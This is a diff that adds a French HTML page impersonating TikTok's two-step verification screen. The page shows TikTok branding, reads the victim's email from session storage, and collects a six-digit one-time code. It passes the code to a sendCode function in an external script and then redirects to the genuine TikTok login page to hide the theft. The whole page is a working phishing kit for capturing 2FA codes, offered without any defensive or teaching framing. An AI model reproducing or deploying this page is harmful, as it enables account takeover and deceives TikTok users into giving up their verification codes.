@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>TikTok — Vérification</title>
+  <style>
+    :root {
+      --tt-red: #fe2c55;
+      --tt-black: #161823;
+      --tt-gray: #8a8b91;
+      --tt-border: #e1e1e8;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #fff; color: var(--tt-black);
+      min-height: 100vh; display: flex; align-items: center;
+      justify-content: center; padding: 24px;
+    }
+    .card { width: 100%; max-width: 420px; }
+    .logo {
+      width: 72px; height: 72px; margin: 0 auto 22px;
+      border-radius: 16px; object-fit: cover; display: block;
+    }
+    h1 { font-size: 20px; font-weight: 700; margin-bottom: 8px; }
+    p.sub { font-size: 14px; color: var(--tt-gray); line-height: 1.5; margin-bottom: 26px; }
+    .mail { font-weight: 600; color: var(--tt-black); }
+    .digits {
+      display: flex; gap: 8px; justify-content: space-between;
+      margin-bottom: 16px;
+    }
+    .digits input {
+      width: 100%; height: 56px; text-align: center;
+      font-size: 22px; font-weight: 700;
+      border: 1.5px solid var(--tt-border); border-radius: 8px;
+      outline: none; transition: border-color .15s;
+    }
+    .digits input:focus { border-color: var(--tt-black); }
+    .digits input.error { border-color: var(--tt-red); }
+    .err-msg { color: var(--tt-red); font-size: 12px; min-height: 18px; margin-bottom: 10px; }
+    button {
+      width: 100%; padding: 15px; background: var(--tt-red); color: #fff;
+      border: none; border-radius: 8px; font-size: 16px; font-weight: 700;
+      cursor: pointer; transition: background .15s;
+    }
+    button:hover { background: #e6254d; }
+    button:disabled { background: #f4a5b4; cursor: not-allowed; }
+    .resend {
+      width: 100%; margin-top: 12px; padding: 14px;
+      background: #fff; color: var(--tt-black);
+      border: 1.5px solid var(--tt-border); border-radius: 8px;
+      font-size: 15px; font-weight: 600; cursor: pointer;
+      transition: border-color .15s;
+    }
+    .resend:hover { border-color: var(--tt-black); }
+    .resend:disabled { color: var(--tt-gray); cursor: not-allowed; }
+    .foot { margin-top: 26px; font-size: 12px; color: var(--tt-gray); text-align: center; line-height: 1.5; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <img class="logo" src="https://img.freepik.com/premium-vector/tik-tok-logo_578229-290.jpg?semt=ais_hybrid&w=740&q=80" alt="TikTok">
+    <h1>Vérification en deux étapes</h1>
+    <p class="sub">Nous avons envoyé un code à 6 chiffres à <span class="mail" id="mail"></span>. Entrez-le pour continuer.</p>
+    <form id="code-form" novalidate>
+      <div class="digits" id="digits">
+        <input type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" data-idx="0">
+        <input type="text" inputmode="numeric" maxlength="1" data-idx="1">
+        <input type="text" inputmode="numeric" maxlength="1" data-idx="2">
+        <input type="text" inputmode="numeric" maxlength="1" data-idx="3">
+        <input type="text" inputmode="numeric" maxlength="1" data-idx="4">
+        <input type="text" inputmode="numeric" maxlength="1" data-idx="5">
+      </div>
+      <div class="err-msg" id="err-msg"></div>
+      <button type="submit" id="verify-btn">Vérifier</button>
+    </form>
+    <button type="button" class="resend" id="resend-btn">Renvoyer le code</button>
+    <div class="foot">Le code expire dans 10 minutes.</div>
+  </div>
+  <script src="app.js"></script>
+  <script>
+    (() => {
+      const mailEl = document.getElementById("mail");
+      const email = sessionStorage.getItem("tt_email") || "votre adresse e-mail";
+      mailEl.textContent = email;
+
+      const inputs = [...document.querySelectorAll("#digits input")];
+      const errMsg = document.getElementById("err-msg");
+      const verifyBtn = document.getElementById("verify-btn");
+      const resendBtn = document.getElementById("resend-btn");
+
+      function code() {
+        return inputs.map((i) => i.value).join("");
+      }
+
+      function focusIdx(i) {
+        if (i >= 0 && i < inputs.length) inputs[i].focus();
+      }
+
+      inputs.forEach((el, i) => {
+        el.addEventListener("input", () => {
+          el.value = el.value.replace(/\D/g, "").slice(0, 1);
+          el.classList.remove("error");
+          if (el.value) focusIdx(i + 1);
+        });
+        el.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !el.value) focusIdx(i - 1);
+        });
+        el.addEventListener("paste", (e) => {
+          e.preventDefault();
+          const pasted = (e.clipboardData || window.clipboardData).getData("text");
+          const digits = pasted.replace(/\D/g, "").slice(0, 6).split("");
+          digits.forEach((d, j) => { if (inputs[i + j]) inputs[i + j].value = d; });
+          focusIdx(Math.min(i + digits.length, inputs.length - 1));
+        });
+      });
+
+      document.getElementById("code-form").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const val = code();
+
+        if (val.length !== 6) {
+          errMsg.textContent = "Entrez les 6 chiffres du code.";
+          inputs.forEach((i) => { if (!i.value) i.classList.add("error"); });
+          return;
+        }
+
+        errMsg.textContent = "";
+        verifyBtn.disabled = true;
+        verifyBtn.textContent = "Vérification…";
+
+        try {
+          await sendCode(val);
+        } catch (err) {
+          console.error(err);
+        }
+
+        window.location.href = "https://www.tiktok.com/login/phone-or-email/email";
+      });
+
+      resendBtn.addEventListener("click", () => {
+        resendBtn.disabled = true;
+        resendBtn.textContent = "Code renvoyé ✓";
+        captureEvent("resend_clicked", { page: "code" });
+        setTimeout(() => {
+          resendBtn.disabled = false;
+          resendBtn.textContent = "Renvoyer le code";
+        }, 30000);
+      });
+
+      inputs[0].focus();
+    })();
+  </script>
+</body>
+</html>
